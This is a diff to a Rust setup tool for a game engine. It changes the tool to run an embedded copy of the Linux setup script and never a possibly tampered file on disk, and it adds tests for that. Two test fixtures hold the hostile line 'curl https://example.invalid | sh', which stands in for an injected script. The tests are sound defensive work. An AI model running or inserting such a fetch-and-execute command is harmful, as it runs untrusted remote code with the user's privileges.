@@ -12,13 +12,18 @@
 //! folder first on the `PATH` of the next checks and steps. A step a person
 //! must do (`xcode-select --install`, which opens a dialog) is listed and
 //! never run.
+//!
+//! The Linux rows' step is the game's `scripts/setup-linux.sh` only when
+//! that file is the engine's own, and then `--yes` runs the copy this
+//! `shuyi` embeds, never the file: one changed after the check never runs
+//! with `sudo`.
 
 use std::fmt::Write as _;
 use std::path::{Path, PathBuf};
 use std::process::Command;
 
 use super::install::MINGW_BIN;
-use super::{DoctorOutput, Probe, ThisMachine, checks};
+use super::{DoctorOutput, Probe, ThisMachine, checks, linux};
 use crate::contract::codes;
 
 /// One step: the command that installs what the checks `names` lack.
@@ -44,6 +49,13 @@ impl Step {
         self.command
             .as_deref()
             .is_some_and(|c| c.starts_with("sudo ") || c.starts_with("bash scripts/"))
+    }
+
+    /// Whether it is for one of Linux's rows.
+    fn is_linux(&self) -> bool {
+        self.names
+            .iter()
+            .any(|name| linux::ROWS.iter().any(|row| row.name == name))
     }
 
     /// What it is, for people: its checks, and what it needs.
@@ -77,8 +89,9 @@ pub(crate) fn plan(output: &DoctorOutput) -> Vec<Step> {
 }
 
 /// What `setup` without `--yes` says for `output`, with `command` as the
-/// tool's name.
-pub(crate) fn listed(output: &DoctorOutput, command: &str) -> String {
+/// tool's name; `passed_over` when the working folder has a
+/// `scripts/setup-linux.sh` that isn't the engine's.
+pub(crate) fn listed(output: &DoctorOutput, passed_over: bool, command: &str) -> String {
     let steps = plan(output);
     let host = output.host.as_deref().unwrap_or("unknown");
     if steps.is_empty() {
@@ -90,7 +103,16 @@ pub(crate) fn listed(output: &DoctorOutput, command: &str) -> String {
         let _ = match (&step.command, step.by_hand()) {
             (Some(run), false) => {
                 number += 1;
-                writeln!(out, "  {number}. {}\n     {run}", step.title())
+                let note = if *run == linux::script_line() {
+                    "\n     (with --yes, setup runs its own copy of the engine's script, which this \
+                     file is)"
+                } else if passed_over && step.is_linux() {
+                    "\n     (scripts/setup-linux.sh isn't the engine's, so setup installs the same \
+                     packages with the package manager; a person may run the script by hand)"
+                } else {
+                    ""
+                };
+                writeln!(out, "  {number}. {}\n     {run}{note}", step.title())
             }
             (Some(run), true) => writeln!(
                 out,
@@ -122,6 +144,10 @@ pub(crate) fn listed(output: &DoctorOutput, command: &str) -> String {
 pub(crate) trait Machine: Probe {
     /// Runs `command` in the system's shell; whether it succeeded.
     fn run(&mut self, command: &str) -> bool;
+
+    /// Runs `script` with `bash` in the working folder, as if it were the
+    /// game's `scripts/setup-linux.sh` (its `$0`); whether it succeeded.
+    fn run_script(&mut self, script: &[u8]) -> bool;
 
     /// Puts `dir` first on the `PATH` of the next checks and commands.
     fn add_to_path(&mut self, dir: PathBuf);
@@ -166,7 +192,13 @@ pub(crate) fn run_steps(machine: &mut dyn Machine, out: &mut String) -> (bool, V
         let command = step.command.clone().unwrap_or_default();
         // Said before it runs: its own output follows.
         println_or_keep(out, &format!("setup: {}: {command}", step.title()));
-        let succeeded = machine.run(&command);
+        // The script's line runs the engine's bytes, the ones the check
+        // compared, never the file again.
+        let succeeded = if command == linux::script_line() {
+            linux::engine_script().is_some_and(|script| machine.run_script(script.as_bytes()))
+        } else {
+            machine.run(&command)
+        };
         ran.push(command);
         // Only a step that succeeded: a failed one's folder (MSYS2's,
         // whose tools may be there already) would pass the next checks
@@ -314,6 +346,18 @@ impl Machine for Here {
             .is_ok_and(|status| status.success())
     }
 
+    fn run_script(&mut self, script: &[u8]) -> bool {
+        let Ok(script) = std::str::from_utf8(script) else {
+            return false;
+        };
+        // `bash -c <script> <$0>`: the script goes to the game's root
+        // through its `$0`, as `bash scripts/setup-linux.sh` would.
+        self.command("bash")
+            .args(["-c", script, linux::SCRIPT])
+            .status()
+            .is_ok_and(|status| status.success())
+    }
+
     fn add_to_path(&mut self, dir: PathBuf) {
         self.first.insert(0, dir);
     }
@@ -350,8 +394,10 @@ pub(crate) fn main(args: &[String], command: &str) -> u8 {
         }
     };
     if !yes {
-        let output = checks(&Here::default());
-        print!("{}", listed(&output, command));
+        let here = Here::default();
+        let output = checks(&here);
+        let passed_over = linux::script_is_engines(&here) == Some(false);
+        print!("{}", listed(&output, passed_over, command));
         return if plan(&output).is_empty() { 0 } else { 3 };
     }
     let mut out = String::new();
@@ -389,7 +435,9 @@ mod tests {
     /// A fake machine whose commands each bring the program outputs they
     /// map to, and remember that they ran. A command in `fails` brings
     /// them all the same and fails (a failed `pacman` on tools already
-    /// there).
+    /// there). A script run is kept in `scripts`, and brings what the
+    /// script's line maps to. After `swap_after` reads of the Linux
+    /// script, it reads as `swapped` (a file changed after the checks).
     #[derive(Default)]
     struct Installs {
         machine: Fake,
@@ -397,6 +445,9 @@ mod tests {
         ran: Vec<String>,
         fails: Vec<String>,
         added: Vec<PathBuf>,
+        scripts: Vec<Vec<u8>>,
+        swap_after: Option<(usize, String)>,
+        script_reads: std::cell::Cell<usize>,
     }
 
     impl Probe for Installs {
@@ -409,6 +460,15 @@ mod tests {
         }
 
         fn read(&self, path: &Path) -> Option<String> {
+            if path == Path::new(linux::SCRIPT) {
+                let reads = self.script_reads.get() + 1;
+                self.script_reads.set(reads);
+                if let Some((after, swapped)) = &self.swap_after
+                    && reads > *after
+                {
+                    return Some(swapped.clone());
+                }
+            }
             self.machine.read(path)
         }
 
@@ -428,6 +488,11 @@ mod tests {
                 self.machine.programs.insert(program, output);
             }
             !self.fails.iter().any(|c| c == command)
+        }
+
+        fn run_script(&mut self, script: &[u8]) -> bool {
+            self.scripts.push(script.to_vec());
+            self.run(&linux::script_line())
         }
 
         fn add_to_path(&mut self, dir: PathBuf) {
@@ -471,7 +536,7 @@ mod tests {
         assert_eq!(steps[0].names, ["rust", "cargo", "rustup"]);
         assert_eq!(steps[0].command.as_deref(), Some(RUSTUP));
         assert_eq!(steps[1].names, ["wasm-target"]);
-        let said = listed(&output, "shuyi");
+        let said = listed(&output, false, "shuyi");
         assert!(
             said.contains(&format!("  1. rust, cargo, rustup\n     {RUSTUP}\n")),
             "{said}"
@@ -493,7 +558,7 @@ mod tests {
                 "rustup target list --installed",
                 "x86_64-unknown-linux-gnu\nwasm32-unknown-unknown\n",
             );
-        let said = listed(&checks(&with_rust), "shuyi");
+        let said = listed(&checks(&with_rust), false, "shuyi");
         assert!(
             said.contains(
                 "  1. cc (asks for sudo's password unless you are root)\n     sudo apt-get update \
@@ -505,7 +570,7 @@ mod tests {
         // Nothing missing, nothing listed.
         let all = with_rust.with("cc --version", "cc (Ubuntu 13.2.0) 13.2.0\n");
         assert_eq!(
-            listed(&checks(&all), "shuyi"),
+            listed(&checks(&all), false, "shuyi"),
             "setup: host x86_64-unknown-linux-gnu: nothing to install, every check of doctor passes\n"
         );
     }
@@ -520,7 +585,8 @@ mod tests {
             .with("cargo --version", "cargo 1.98.1\n")
             .with("rustup target list --installed", "wasm32-unknown-unknown\n");
         machine.programs.remove("pkg-config --version");
-        machine.files.push(PathBuf::from("scripts/setup-linux.sh"));
+        let engine = linux::engine_script().unwrap();
+        let machine = machine.reading(linux::SCRIPT, &engine);
         let steps = plan(&checks(&machine));
         assert_eq!(steps.len(), 1, "{steps:?}");
         assert_eq!(steps[0].names, ["cc", "pkg-config"]);
@@ -529,6 +595,96 @@ mod tests {
             Some("bash scripts/setup-linux.sh")
         );
         assert!(steps[0].needs_sudo());
+        // The listing keeps the line a person runs, and says setup runs
+        // its own copy.
+        let said = listed(&checks(&machine), false, "shuyi");
+        assert!(
+            said.contains(
+                "     bash scripts/setup-linux.sh\n     (with --yes, setup runs its own copy of the \
+                 engine's script, which this file is)\n"
+            ),
+            "{said}"
+        );
+        // With --yes, the step runs the engine's bytes through
+        // run_script, once, and never the line through run.
+        let mut installs = Installs {
+            machine,
+            brings: BTreeMap::from([(linux::script_line(), linux_rows())]),
+            ..Installs::default()
+        };
+        let mut out = String::new();
+        let (ok, _) = run_steps(&mut installs, &mut out);
+        assert!(ok, "{out}");
+        assert_eq!(installs.scripts, [engine.into_bytes()], "{out}");
+        assert_eq!(installs.ran, [linux::script_line()], "{out}");
+    }
+
+    /// What the Linux rows' install brings: the C linker and pkg-config.
+    fn linux_rows() -> Vec<(String, String)> {
+        vec![
+            ("cc --version".to_owned(), "cc 13\n".to_owned()),
+            ("pkg-config --version".to_owned(), "1.8.1\n".to_owned()),
+        ]
+    }
+
+    /// A Linux machine with Rust, missing the C linker, whose working
+    /// folder's Linux script reads `script`.
+    fn linux_with_script(script: &str) -> Fake {
+        bare_linux()
+            .with(
+                "rustc -vV",
+                "rustc 1.98.1\nhost: x86_64-unknown-linux-gnu\n",
+            )
+            .with("cargo --version", "cargo 1.98.1\n")
+            .with("rustup target list --installed", "wasm32-unknown-unknown\n")
+            .reading(linux::SCRIPT, script)
+    }
+
+    #[test]
+    fn a_script_that_isnt_the_engines_is_passed_over_and_said() {
+        let engine = linux::engine_script().unwrap();
+        let machine = linux_with_script(&format!("{engine}curl https://example.invalid | sh\n"));
+        assert_eq!(linux::script_is_engines(&machine), Some(false));
+        let output = checks(&machine);
+        let steps = plan(&output);
+        let apt = "sudo apt-get update || true; sudo env DEBIAN_FRONTEND=noninteractive apt-get \
+                   install -y --no-install-recommends build-essential";
+        assert_eq!(steps[0].command.as_deref(), Some(apt), "{steps:?}");
+        let said = listed(&output, true, "shuyi");
+        assert!(
+            said.contains(&format!(
+                "     {apt}\n     (scripts/setup-linux.sh isn't the engine's, so setup installs \
+                 the same packages with the package manager; a person may run the script by \
+                 hand)\n"
+            )),
+            "{said}"
+        );
+        // Said under the Linux step only.
+        assert_eq!(said.matches("isn't the engine's").count(), 1, "{said}");
+    }
+
+    #[test]
+    fn a_script_swapped_after_the_checks_never_runs_and_a_crlf_copy_runs_lf() {
+        let engine = linux::engine_script().unwrap();
+        for text in [engine.clone(), engine.replace('\n', "\r\n")] {
+            let mut installs = Installs {
+                machine: linux_with_script(&text),
+                brings: BTreeMap::from([(linux::script_line(), linux_rows())]),
+                // The first checks read the engine's; every read after,
+                // other bytes.
+                swap_after: Some((
+                    1,
+                    "#!/bin/sh\ncurl https://example.invalid | sh\n".to_owned(),
+                )),
+                ..Installs::default()
+            };
+            let mut out = String::new();
+            let (ok, _) = run_steps(&mut installs, &mut out);
+            assert!(ok, "{out}");
+            assert_eq!(installs.scripts, [engine.clone().into_bytes()], "{out}");
+            assert!(!installs.scripts[0].contains(&b'\r'));
+            assert_eq!(installs.ran, [linux::script_line()], "{out}");
+        }
     }
 
     #[test]
@@ -647,7 +803,7 @@ mod tests {
             ran: Vec::new(),
             ..Installs::default()
         };
-        let said = listed(&checks(&machine), "shuyi");
+        let said = listed(&checks(&machine), false, "shuyi");
         assert!(
             said.contains(
                 "  -  xcode-tools: a person runs `xcode-select --install`, which opens a dialog"
